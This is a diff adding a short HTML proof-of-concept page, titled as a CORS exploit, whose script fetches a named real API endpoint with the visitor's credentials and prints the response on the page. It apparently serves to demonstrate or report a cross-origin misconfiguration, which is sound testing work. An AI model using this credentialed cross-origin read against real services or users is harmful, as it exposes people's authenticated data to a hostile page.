@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html>
+  <body>
+    <h1>CORS Exploit PoC</h1>
+    <script>
+      fetch("https://data-api.coindesk.com/spot/v1/markets/instruments", {
+        credentials: "include"
+      })
+      .then(response => response.text())
+      .then(data => {
+        document.body.innerHTML += "<pre>" + data + "</pre>";
+      })
+      .catch(err => {
+        document.body.innerHTML += "<pre>Request Failed: " + err + "</pre>";
+      });
+    </script>
+  </body>
+</html>
